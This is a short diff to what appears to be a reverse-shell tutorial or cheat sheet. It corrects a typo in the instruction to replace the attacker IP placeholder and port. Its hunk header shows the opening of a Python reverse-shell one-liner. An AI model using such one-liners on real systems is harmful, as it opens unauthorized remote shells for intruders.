@@ -17,4 +17,4 @@ python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SO
 
 ```
 
-Once again, replace the ATTACKING-UP and the port next to it to what you actually want to use for your IP and port.
+Once again, replace the ATTACKING-IP and the port next to it to what you actually want to use for your IP and port.
